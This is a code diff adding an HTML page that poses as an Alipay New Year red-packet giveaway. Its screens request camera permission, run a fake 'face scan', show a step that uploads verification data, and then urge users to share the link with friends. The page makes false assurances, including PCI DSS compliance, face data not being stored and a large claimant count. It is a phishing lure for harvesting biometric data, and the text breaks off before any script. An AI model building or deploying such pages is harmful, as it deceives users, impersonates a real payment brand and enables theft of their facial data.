@@ -1,0 +1,1421 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>支付宝 - 新年红包领取</title>
+<style>
+  /* ===== RESET & BASE ===== */
+  *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+  :root {
+    --primary: #1677FF;
+    --primary-dark: #0F5FD3;
+    --red: #E53935;
+    --red-dark: #B71C1C;
+    --gold: #FFB300;
+    --gold-light: #FFD54F;
+    --bg: #F5F7FA;
+    --text: #1A1A2E;
+    --text-sec: #6B7280;
+    --white: #FFFFFF;
+    --success: #10B981;
+    --error: #EF4444;
+    --radius: 12px;
+    --shadow: 0 4px 20px rgba(0,0,0,0.08);
+    --shadow-lg: 0 8px 40px rgba(0,0,0,0.12);
+    --transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+  }
+  html, body {
+    font-family: -apple-system, BlinkMacSystemFont, 'SF Pro Display', 'Segoe UI', Roboto, 'PingFang SC', 'Microsoft YaHei', sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    min-height: 100vh;
+    overflow-x: hidden;
+    -webkit-font-smoothing: antialiased;
+  }
+  .app-container {
+    max-width: 430px;
+    margin: 0 auto;
+    min-height: 100vh;
+    position: relative;
+    background: var(--white);
+    overflow: hidden;
+  }
+
+  /* ===== HEADER ===== */
+  .app-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 14px 18px;
+    background: var(--white);
+    border-bottom: 1px solid #F0F0F0;
+    position: sticky;
+    top: 0;
+    z-index: 10;
+  }
+  .app-header .logo {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    font-weight: 600;
+    font-size: 17px;
+    color: var(--primary);
+  }
+  .app-header .logo svg { width: 28px; height: 28px; }
+  .app-header .menu-btn {
+    width: 36px; height: 36px;
+    border: none; background: none;
+    cursor: pointer;
+    display: flex; align-items: center; justify-content: center;
+    border-radius: 50%;
+    transition: var(--transition);
+  }
+  .app-header .menu-btn:hover { background: #F5F5F5; }
+  .app-header .menu-btn svg { width: 22px; height: 22px; color: var(--text); }
+
+  /* ===== SCREENS ===== */
+  .screen {
+    position: absolute;
+    top: 0; left: 0; right: 0; bottom: 0;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity 0.4s ease, transform 0.4s ease;
+    transform: translateY(20px);
+    z-index: 1;
+    overflow-y: auto;
+    overflow-x: hidden;
+  }
+  .screen.active {
+    opacity: 1;
+    pointer-events: auto;
+    transform: translateY(0);
+    z-index: 10;
+  }
+
+  /* ===== SCREEN 1: LANDING ===== */
+  .landing-screen {
+    background: linear-gradient(180deg, #E53935 0%, #C62828 60%, #8E1818 100%);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 40px 24px 30px;
+  }
+  .landing-hero {
+    text-align: center;
+    margin-bottom: 40px;
+  }
+  .landing-hero .year-badge {
+    display: inline-block;
+    background: rgba(255,255,255,0.15);
+    backdrop-filter: blur(10px);
+    border: 1px solid rgba(255,255,255,0.25);
+    border-radius: 20px;
+    padding: 6px 18px;
+    font-size: 13px;
+    color: #FFD54F;
+    margin-bottom: 16px;
+    letter-spacing: 2px;
+  }
+  .landing-hero h1 {
+    font-size: 32px;
+    font-weight: 700;
+    color: #fff;
+    margin-bottom: 8px;
+    text-shadow: 0 2px 10px rgba(0,0,0,0.2);
+  }
+  .landing-hero .sub {
+    font-size: 15px;
+    color: rgba(255,255,255,0.85);
+    line-height: 1.6;
+  }
+  .landing-amount {
+    background: linear-gradient(135deg, #FFD54F, #FFB300);
+    border-radius: 16px;
+    padding: 24px 40px;
+    margin-bottom: 30px;
+    box-shadow: 0 6px 24px rgba(255,179,0,0.3);
+    text-align: center;
+    position: relative;
+    overflow: hidden;
+  }
+  .landing-amount::before {
+    content: '';
+    position: absolute;
+    top: -50%; left: -50%;
+    width: 200%; height: 200%;
+    background: radial-gradient(circle, rgba(255,255,255,0.2) 0%, transparent 60%);
+    animation: shimmer 3s infinite;
+  }
+  @keyframes shimmer {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+  }
+  .landing-amount .label {
+    font-size: 13px;
+    color: #8D6E00;
+    margin-bottom: 4px;
+    position: relative;
+  }
+  .landing-amount .value {
+    font-size: 48px;
+    font-weight: 800;
+    color: #7B5D00;
+    position: relative;
+  }
+  .landing-amount .value small { font-size: 22px; }
+  .landing-features {
+    display: grid;
+    grid-template-columns: 1fr 1fr 1fr;
+    gap: 12px;
+    width: 100%;
+    margin-bottom: 30px;
+  }
+  .feature-item {
+    background: rgba(255,255,255,0.12);
+    backdrop-filter: blur(8px);
+    border: 1px solid rgba(255,255,255,0.2);
+    border-radius: 12px;
+    padding: 16px 10px;
+    text-align: center;
+    color: #fff;
+  }
+  .feature-item .icon { font-size: 24px; margin-bottom: 6px; }
+  .feature-item .txt { font-size: 12px; opacity: 0.9; line-height: 1.4; }
+  .landing-cta {
+    width: 100%;
+    max-width: 280px;
+    padding: 16px;
+    border: none;
+    border-radius: 50px;
+    background: linear-gradient(135deg, #FFB300, #FFD54F);
+    color: #5D4037;
+    font-size: 17px;
+    font-weight: 700;
+    cursor: pointer;
+    box-shadow: 0 4px 20px rgba(255,179,0,0.4);
+    transition: var(--transition);
+    letter-spacing: 1px;
+  }
+  .landing-cta:hover { transform: translateY(-2px); box-shadow: 0 6px 25px rgba(255,179,0,0.5); }
+  .landing-cta:active { transform: translateY(0); }
+  .landing-trust {
+    margin-top: 24px;
+    text-align: center;
+    color: rgba(255,255,255,0.5);
+    font-size: 11px;
+    line-height: 1.8;
+  }
+  .landing-trust .lock-icon { display: inline-flex; align-items: center; gap: 4px; }
+  .landing-trust svg { width: 14px; height: 14px; }
+
+  /* Floating decorations */
+  .deco {
+    position: absolute;
+    pointer-events: none;
+    opacity: 0.15;
+  }
+  .deco-1 { top: 60px; left: -20px; font-size: 60px; transform: rotate(-15deg); }
+  .deco-2 { top: 120px; right: -10px; font-size: 45px; transform: rotate(20deg); }
+  .deco-3 { bottom: 200px; left: 20px; font-size: 35px; transform: rotate(-10deg); }
+
+  /* ===== SCREEN 2: PERMISSION ===== */
+  .perm-screen {
+    background: var(--white);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 60px 24px 30px;
+  }
+  .perm-icon {
+    width: 80px; height: 80px;
+    background: linear-gradient(135deg, #E3F2FD, #BBDEFB);
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    margin-bottom: 24px;
+    animation: pulse 2s infinite;
+  }
+  @keyframes pulse {
+    0%, 100% { box-shadow: 0 0 0 0 rgba(22,119,255,0.3); }
+    50% { box-shadow: 0 0 0 15px rgba(22,119,255,0); }
+  }
+  .perm-icon svg { width: 40px; height: 40px; color: var(--primary); }
+  .perm-screen h2 {
+    font-size: 22px;
+    font-weight: 700;
+    color: var(--text);
+    margin-bottom: 10px;
+    text-align: center;
+  }
+  .perm-screen .desc {
+    font-size: 14px;
+    color: var(--text-sec);
+    text-align: center;
+    line-height: 1.8;
+    max-width: 280px;
+    margin-bottom: 30px;
+  }
+  .perm-list {
+    width: 100%;
+    max-width: 300px;
+    margin-bottom: 30px;
+  }
+  .perm-item {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 12px 0;
+    border-bottom: 1px solid #F0F0F0;
+  }
+  .perm-item:last-child { border-bottom: none; }
+  .perm-item .pi-icon {
+    width: 36px; height: 36px;
+    background: #E8F5E9;
+    border-radius: 10px;
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+  }
+  .perm-item .pi-icon svg { width: 18px; height: 18px; color: var(--success); }
+  .perm-item .pi-text { font-size: 13px; color: var(--text); line-height: 1.4; }
+  .perm-btns {
+    width: 100%;
+    max-width: 280px;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+  }
+  .btn-allow {
+    padding: 15px;
+    border: none;
+    border-radius: 50px;
+    background: var(--primary);
+    color: #fff;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: var(--transition);
+    box-shadow: 0 4px 15px rgba(22,119,255,0.3);
+  }
+  .btn-allow:hover { background: var(--primary-dark); transform: translateY(-1px); }
+  .btn-deny {
+    padding: 14px;
+    border: 1px solid #E0E0E0;
+    border-radius: 50px;
+    background: var(--white);
+    color: var(--text-sec);
+    font-size: 14px;
+    cursor: pointer;
+    transition: var(--transition);
+  }
+  .btn-deny:hover { background: #F5F5F5; }
+
+  /* ===== SCREEN 3: FACE SCAN ===== */
+  .scan-screen {
+    background: #0A0A0A;
+    display: flex;
+    flex-direction: column;
+  }
+  .scan-header {
+    display: flex;
+    align-items: center;
+    padding: 14px 18px;
+    background: rgba(0,0,0,0.8);
+    backdrop-filter: blur(10px);
+    position: absolute;
+    top: 0; left: 0; right: 0;
+    z-index: 20;
+  }
+  .scan-header .back-btn {
+    width: 32px; height: 32px;
+    border: none; background: none;
+    cursor: pointer;
+    display: flex; align-items: center; justify-content: center;
+    color: #fff;
+  }
+  .scan-header .back-btn svg { width: 20px; height: 20px; }
+  .scan-header .title {
+    flex: 1;
+    text-align: center;
+    color: #fff;
+    font-size: 16px;
+    font-weight: 600;
+    margin-right: 32px;
+  }
+  .scan-viewport {
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+    overflow: hidden;
+  }
+  .scan-viewport video {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+  }
+  .scan-viewport canvas {
+    position: absolute;
+    top: 0; left: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+  }
+  .scan-guide {
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    width: 220px; height: 220px;
+    z-index: 5;
+  }
+  .scan-guide .oval {
+    width: 100%; height: 100%;
+    border: 2px solid rgba(255,255,255,0.35);
+    border-radius: 50%;
+    position: relative;
+  }
+  .scan-guide .corner {
+    position: absolute;
+    width: 28px; height: 28px;
+    border-color: #FFB300;
+    border-style: solid;
+  }
+  .scan-guide .corner.tl { top: -3px; left: -3px; border-width: 3px 0 0 3px; border-radius: 4px 0 0 0; }
+  .scan-guide .corner.tr { top: -3px; right: -3px; border-width: 3px 3px 0 0; border-radius: 0 4px 0 0; }
+  .scan-guide .corner.bl { bottom: -3px; left: -3px; border-width: 0 0 3px 3px; border-radius: 0 0 0 4px; }
+  .scan-guide .corner.br { bottom: -3px; right: -3px; border-width: 0 3px 3px 0; border-radius: 0 0 4px 0; }
+  .scan-laser {
+    position: absolute;
+    top: 10%;
+    left: 10%;
+    right: 10%;
+    height: 2px;
+    background: linear-gradient(90deg, transparent, #FFB300, transparent);
+    box-shadow: 0 0 12px #FFB300, 0 0 30px rgba(255,179,0,0.3);
+    animation: laserScan 2.5s ease-in-out infinite;
+    z-index: 6;
+  }
+  @keyframes laserScan {
+    0% { top: 10%; opacity: 1; }
+    50% { opacity: 0.4; }
+    100% { top: 85%; opacity: 1; }
+  }
+  .scan-face-dots {
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    width: 160px; height: 200px;
+    z-index: 4;
+  }
+  .scan-dot {
+    position: absolute;
+    width: 6px; height: 6px;
+    background: #FFB300;
+    border-radius: 50%;
+    opacity: 0;
+    animation: dotAppear 2.5s ease-in-out infinite;
+  }
+  @keyframes dotAppear {
+    0%, 100% { opacity: 0; }
+    30% { opacity: 1; }
+    70% { opacity: 1; }
+    80% { opacity: 0; }
+  }
+  .scan-instruction {
+    position: absolute;
+    bottom: 80px;
+    left: 0; right: 0;
+    text-align: center;
+    color: #fff;
+    font-size: 15px;
+    z-index: 10;
+    padding: 0 24px;
+    text-shadow: 0 1px 4px rgba(0,0,0,0.5);
+  }
+  .scan-progress-ring {
+    position: absolute;
+    bottom: 140px;
+    left: 50%;
+    transform: translateX(-50%);
+    z-index: 10;
+    display: none;
+  }
+  .scan-bottom {
+    padding: 20px 24px 30px;
+    background: rgba(0,0,0,0.9);
+    backdrop-filter: blur(10px);
+  }
+  .scan-step-indicator {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    margin-bottom: 16px;
+  }
+  .step-dot {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: rgba(255,255,255,0.2);
+    transition: var(--transition);
+  }
+  .step-dot.active { background: #FFB300; width: 20px; border-radius: 4px; }
+  .step-dot.done { background: var(--success); }
+  .scan-capture-btn {
+    width: 64px; height: 64px;
+    border-radius: 50%;
+    border: 3px solid rgba(255,255,255,0.4);
+    background: rgba(255,255,255,0.15);
+    backdrop-filter: blur(4px);
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin: 0 auto;
+    transition: var(--transition);
+    position: relative;
+  }
+  .scan-capture-btn::after {
+    content: '';
+    width: 48px; height: 48px;
+    border-radius: 50%;
+    background: #fff;
+    transition: var(--transition);
+  }
+  .scan-capture-btn:hover { border-color: #FFB300; }
+  .scan-capture-btn:hover::after { background: #FFB300; }
+  .scan-capture-btn:active::after { transform: scale(0.85); }
+  .scan-capture-btn.capturing::after {
+    background: var(--success);
+    animation: captureFlash 0.3s ease;
+  }
+  @keyframes captureFlash {
+    0% { transform: scale(1); }
+    50% { transform: scale(0.7); }
+    100% { transform: scale(1); }
+  }
+
+  /* ===== SCREEN 4: PROCESSING ===== */
+  .process-screen {
+    background: var(--white);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 80px 24px 30px;
+  }
+  .process-anim {
+    width: 120px; height: 120px;
+    position: relative;
+    margin-bottom: 30px;
+  }
+  .process-circle {
+    width: 100%; height: 100%;
+    border: 3px solid #E0E0E0;
+    border-top-color: var(--primary);
+    border-radius: 50%;
+    animation: spinCircle 1.2s linear infinite;
+  }
+  @keyframes spinCircle {
+    to { transform: rotate(360deg); }
+  }
+  .process-check {
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    width: 40px; height: 40px;
+    display: none;
+  }
+  .process-check svg { width: 40px; height: 40px; color: var(--success); }
+  .process-screen h2 {
+    font-size: 20px;
+    font-weight: 700;
+    color: var(--text);
+    margin-bottom: 8px;
+  }
+  .process-screen .status-text {
+    font-size: 14px;
+    color: var(--text-sec);
+    margin-bottom: 30px;
+    min-height: 20px;
+  }
+  .process-bar {
+    width: 100%;
+    max-width: 280px;
+    height: 4px;
+    background: #E5E7EB;
+    border-radius: 2px;
+    overflow: hidden;
+    margin-bottom: 8px;
+  }
+  .process-bar .fill {
+    height: 100%;
+    background: linear-gradient(90deg, var(--primary), var(--gold));
+    width: 0%;
+    border-radius: 2px;
+    transition: width 0.3s ease;
+  }
+  .process-pct {
+    font-size: 13px;
+    color: var(--text-sec);
+    margin-bottom: 30px;
+  }
+  .process-steps {
+    width: 100%;
+    max-width: 280px;
+  }
+  .process-step {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 14px 0;
+    border-bottom: 1px solid #F5F5F5;
+    opacity: 0.4;
+    transition: var(--transition);
+  }
+  .process-step.active, .process-step.done { opacity: 1; }
+  .process-step .ps-icon {
+    width: 28px; height: 28px;
+    border-radius: 50%;
+    background: #E5E7EB;
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+    font-size: 12px;
+    color: #9CA3AF;
+    font-weight: 600;
+  }
+  .process-step.active .ps-icon { background: var(--primary); color: #fff; }
+  .process-step.done .ps-icon { background: var(--success); color: #fff; }
+  .process-step .ps-text { font-size: 13px; color: var(--text); }
+
+  /* ===== SCREEN 5: RESULT ===== */
+  .result-screen {
+    background: var(--bg);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 30px 24px;
+  }
+  .result-card {
+    background: var(--white);
+    border-radius: 20px;
+    padding: 30px 24px;
+    width: 100%;
+    text-align: center;
+    box-shadow: var(--shadow);
+    margin-bottom: 16px;
+  }
+  .result-card .success-anim {
+    width: 70px; height: 70px;
+    margin: 0 auto 16px;
+  }
+  .result-card .success-anim svg {
+    width: 70px; height: 70px;
+    color: var(--success);
+  }
+  .result-card h2 {
+    font-size: 22px;
+    font-weight: 700;
+    color: var(--text);
+    margin-bottom: 6px;
+  }
+  .result-card .result-sub {
+    font-size: 13px;
+    color: var(--text-sec);
+    margin-bottom: 20px;
+  }
+  .result-amount-box {
+    background: linear-gradient(135deg, #FFF8E1, #FFECB3);
+    border-radius: 16px;
+    padding: 20px;
+    margin-bottom: 20px;
+    border: 1px solid #FFE082;
+  }
+  .result-amount-box .ra-label {
+    font-size: 12px;
+    color: #8D6E00;
+    margin-bottom: 4px;
+  }
+  .result-amount-box .ra-value {
+    font-size: 42px;
+    font-weight: 800;
+    color: #7B5D00;
+  }
+  .result-amount-box .ra-value small { font-size: 20px; }
+  .result-info {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 12px;
+    margin-bottom: 20px;
+  }
+  .result-info .ri-item {
+    background: #F9FAFB;
+    border-radius: 10px;
+    padding: 12px;
+    text-align: left;
+  }
+  .ri-item .ri-label {
+    font-size: 11px;
+    color: var(--text-sec);
+    margin-bottom: 4px;
+  }
+  .ri-item .ri-value {
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--text);
+    word-break: break-all;
+  }
+  .result-actions {
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+    width: 100%;
+  }
+  .result-actions .btn {
+    width: 100%;
+    padding: 15px;
+    border: none;
+    border-radius: 50px;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: var(--transition);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+  }
+  .btn-share {
+    background: linear-gradient(135deg, var(--red), var(--red-dark));
+    color: #fff;
+    box-shadow: 0 4px 15px rgba(229,57,53,0.3);
+  }
+  .btn-share:hover { transform: translateY(-2px); box-shadow: 0 6px 20px rgba(229,57,53,0.4); }
+  .btn-outline {
+    background: var(--white);
+    color: var(--text);
+    border: 1px solid #E0E0E0;
+  }
+  .btn-outline:hover { background: #F5F5F5; }
+  .result-disclaimer {
+    font-size: 11px;
+    color: #9CA3AF;
+    text-align: center;
+    line-height: 1.6;
+    margin-top: 16px;
+  }
+
+  /* ===== CONFETTI ===== */
+  .confetti-container {
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    pointer-events: none;
+    z-index: 100;
+    overflow: hidden;
+  }
+  .confetti-piece {
+    position: absolute;
+    width: 10px; height: 10px;
+    top: -10px;
+    animation: confettiFall linear forwards;
+  }
+  @keyframes confettiFall {
+    0% { transform: translateY(0) rotate(0deg); opacity: 1; }
+    100% { transform: translateY(100vh) rotate(720deg); opacity: 0; }
+  }
+
+  /* ===== TOAST ===== */
+  .toast {
+    position: fixed;
+    top: 80px;
+    left: 50%;
+    transform: translateX(-50%) translateY(-20px);
+    background: rgba(0,0,0,0.8);
+    color: #fff;
+    padding: 10px 20px;
+    border-radius: 24px;
+    font-size: 13px;
+    z-index: 200;
+    opacity: 0;
+    transition: all 0.3s ease;
+    pointer-events: none;
+    white-space: nowrap;
+  }
+  .toast.show {
+    opacity: 1;
+    transform: translateX(-50%) translateY(0);
+  }
+
+  /* ===== SECURITY BADGE ===== */
+  .security-badge {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+    padding: 8px 16px;
+    background: #F0FDF4;
+    border-radius: 20px;
+    font-size: 12px;
+    color: #166534;
+    margin-top: 12px;
+  }
+  .security-badge svg { width: 14px; height: 14px; }
+
+  /* ===== CONFIG ===== */
+  .config-btn {
+    position: fixed;
+    bottom: 20px;
+    right: 20px;
+    width: 44px; height: 44px;
+    border-radius: 50%;
+    background: rgba(0,0,0,0.6);
+    backdrop-filter: blur(10px);
+    border: none;
+    color: #fff;
+    font-size: 20px;
+    cursor: pointer;
+    z-index: 50;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    transition: var(--transition);
+  }
+  .config-btn:hover { background: rgba(0,0,0,0.8); transform: scale(1.05); }
+
+  /* ===== QR CODE ===== */
+  .qr-section {
+    text-align: center;
+    padding: 16px;
+    background: #F9FAFB;
+    border-radius: 12px;
+    margin-top: 12px;
+  }
+  .qr-section canvas {
+    max-width: 120px;
+    margin: 0 auto;
+    display: block;
+  }
+  .qr-section .qr-label {
+    font-size: 11px;
+    color: var(--text-sec);
+    margin-top: 8px;
+  }
+</style>
+</head>
+<body>
+
+<div class="app-container">
+  <!-- App Header (visible on most screens) -->
+  <div class="app-header" id="appHeader" style="display:none;">
+    <div class="logo">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <rect x="2" y="5" width="20" height="14" rx="2"/>
+        <path d="M2 10h20"/>
+      </svg>
+      <span>Alipay</span>
+    </div>
+    <button class="menu-btn">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <line x1="3" y1="6" x2="21" y2="6"/>
+        <line x1="3" y1="12" x2="21" y2="12"/>
+        <line x1="3" y1="18" x2="21" y2="18"/>
+      </svg>
+    </button>
+  </div>
+
+  <!-- ===== SCREEN 1: LANDING ===== -->
+  <section class="screen active" id="screenLanding">
+    <div class="landing-screen">
+      <div class="deco deco-1">🏮</div>
+      <div class="deco deco-2">🧧</div>
+      <div class="deco deco-3">🎆</div>
+      <div class="landing-hero">
+        <div class="year-badge">🐍 2025 蛇年大吉</div>
+        <h1>新年快乐</h1>
+        <p class="sub">支付宝新年特别活动<br>人脸识别即可领取专属红包</p>
+      </div>
+      <div class="landing-amount">
+        <div class="label">您的专属红包</div>
+        <div class="value"><small>¥</small><span id="landingAmount">88.88</span></div>
+      </div>
+      <div class="landing-features">
+        <div class="feature-item">
+          <div class="icon">🔒</div>
+          <div class="txt">安全加密</div>
+        </div>
+        <div class="feature-item">
+          <div class="icon">⚡</div>
+          <div class="txt">即时到账</div>
+        </div>
+        <div class="feature-item">
+          <div class="icon">🎁</div>
+          <div class="txt">邀请加倍</div>
+        </div>
+      </div>
+      <button class="landing-cta" onclick="goToPerm()">🧧 立即领取红包</button>
+      <div class="landing-trust">
+        <div class="lock-icon">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+          256位SSL加密传输 · 符合PCI DSS标准
+        </div>
+        <div style="margin-top:4px;">已有 <strong id="claimCount">127,439</strong> 人成功领取</div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===== SCREEN 2: PERMISSION ===== -->
+  <section class="screen" id="screenPerm">
+    <div class="perm-screen">
+      <div class="perm-icon">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/>
+          <circle cx="12" cy="13" r="4"/>
+        </svg>
+      </div>
+      <h2>需要摄像头权限</h2>
+      <p class="desc">
+        为了验证您的身份并防止重复领取，<br>
+        我们需要使用前置摄像头进行面部识别
+      </p>
+      <div class="perm-list">
+        <div class="perm-item">
+          <div class="pi-icon">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+          </div>
+          <div class="pi-text">您的面部数据仅用于本次验证，不会被存储</div>
+        </div>
+        <div class="perm-item">
+          <div class="pi-icon">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>
+          </div>
+          <div class="pi-text">采用银行级加密传输，确保数据安全</div>
+        </div>
+        <div class="perm-item">
+          <div class="pi-icon">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
+          </div>
+          <div class="pi-text">整个过程约需10-15秒，请保持光线充足</div>
+        </div>
+      </div>
+      <div class="perm-btns">
+        <button class="btn-allow" onclick="requestCamera()">✅ 允许使用摄像头</button>
+        <button class="btn-deny" onclick="showToast('需要摄像头权限才能继续')">❌ 暂不允许</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===== SCREEN 3: FACE SCAN ===== -->
+  <section class="screen" id="screenScan">
+    <div class="scan-screen">
+      <div class="scan-header">
+        <button class="back-btn" onclick="goToScreen('screenPerm')">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="15 18 9 12 15 6"/></svg>
+        </button>
+        <div class="title">面部识别</div>
+      </div>
+      <div class="scan-viewport">
+        <video id="video" autoplay playsinline muted></video>
+        <canvas id="captureCanvas" style="display:none;"></canvas>
+        <div class="scan-guide">
+          <div class="oval"></div>
+          <div class="corner tl"></div>
+          <div class="corner tr"></div>
+          <div class="corner bl"></div>
+          <div class="corner br"></div>
+        </div>
+        <div class="scan-laser"></div>
+        <div class="scan-face-dots" id="faceDots"></div>
+      </div>
+      <div class="scan-instruction" id="scanInstruction">请将面部放入框内，保持正对屏幕</div>
+      <div class="scan-bottom">
+        <div class="scan-step-indicator">
+          <div class="step-dot active" id="sd1"></div>
+          <div class="step-dot" id="sd2"></div>
+          <div class="step-dot" id="sd3"></div>
+        </div>
+        <button class="scan-capture-btn" id="captureBtn" onclick="captureFace()"></button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===== SCREEN 4: PROCESSING ===== -->
+  <section class="screen" id="screenProcess">
+    <div class="process-screen">
+      <div class="process-anim">
+        <div class="process-circle"></div>
+        <div class="process-check" id="processCheck">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/>
+            <polyline points="22 4 12 14.01 9 11.01"/>
+          </svg>
+        </div>
+      </div>
+      <h2 id="processTitle">正在识别面部特征</h2>
+      <p class="status-text" id="processStatus">请稍候...</p>
+      <div class="process-bar">
+        <div class="fill" id="processFill"></div>
+      </div>
+      <div class="process-pct" id="processPct">0%</div>
+      <div class="process-steps">
+        <div class="process-step active" id="pstep1">
+          <div class="ps-icon">1</div>
+          <div class="ps-text">面部特征提取中</div>
+        </div>
+        <div class="process-step" id="pstep2">
+          <div class="ps-icon">2</div>
+          <div class="ps-text">身份验证比对</div>
+        </div>
+        <div class="process-step" id="pstep3">
+          <div class="ps-icon">3</div>
+          <div class="ps-text">生成红包并加密</div>
+        </div>
+        <div class="process-step" id="pstep4">
+          <div class="ps-icon">4</div>
+          <div class="ps-text">上传验证数据</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===== SCREEN 5: RESULT ===== -->
+  <section class="screen" id="screenResult">
+    <div class="result-screen">
+      <div class="result-card">
+        <div class="success-anim">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/>
+            <polyline points="22 4 12 14.01 9 11.01"/>
+          </svg>
+        </div>
+        <h2>🎉 恭喜您！</h2>
+        <p class="result-sub">身份验证通过，红包已发放</p>
+        <div class="result-amount-box">
+          <div class="ra-label">红包金额</div>
+          <div class="ra-value"><small>¥</small><span id="resultAmount">88.88</span></div>
+        </div>
+        <div class="result-info">
+          <div class="ri-item">
+            <div class="ri-label">交易编号</div>
+            <div class="ri-value" id="txId">TXN-2025-XXXXXX</div>
+          </div>
+          <div class="ri-item">
+            <div class="ri-label">领取时间</div>
+            <div class="ri-value" id="claimTime">--:--:--</div>
+          </div>
+        </div>
+        <div class="security-badge">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><polyline points="9 12 11 14 15 10"/></svg>
+          数据已加密上传 · 符合隐私保护规范
+        </div>
+      </div>
+      <div class="result-card">
+        <p class="result-sub" style="margin-bottom:12px;">邀请好友一起领红包，金额翻倍！</p>
+        <div class="qr-section">
+          <canvas id="qrCanvas" width="120" height="120"></canvas>
+          <div class="qr-label">长按识别二维码分享</div>
+        </div>
+      </div>
+      <div class="result-actions">
+        <button class="btn btn-share" onclick="shareLink()">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="18" cy="5" r="3"/><circle cx="6" cy="12" r="3"/><circle cx="18" cy="19" r="3"/><line x1="8.59" y1="13.51" x2="15.42" y2="17.49"/><line x1="15.41" y1="6.51" x2="8.59" y2="10.49"/></svg>
+          分享给好友领取
+        </button>
+        <button class="btn btn-outline" onclick="copyShareUrl()">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>
+          复制链接
+        </button>
+      </div>
+      <p class="result-disclaimer">
+        本活动最终解释权归支付宝所有<br>
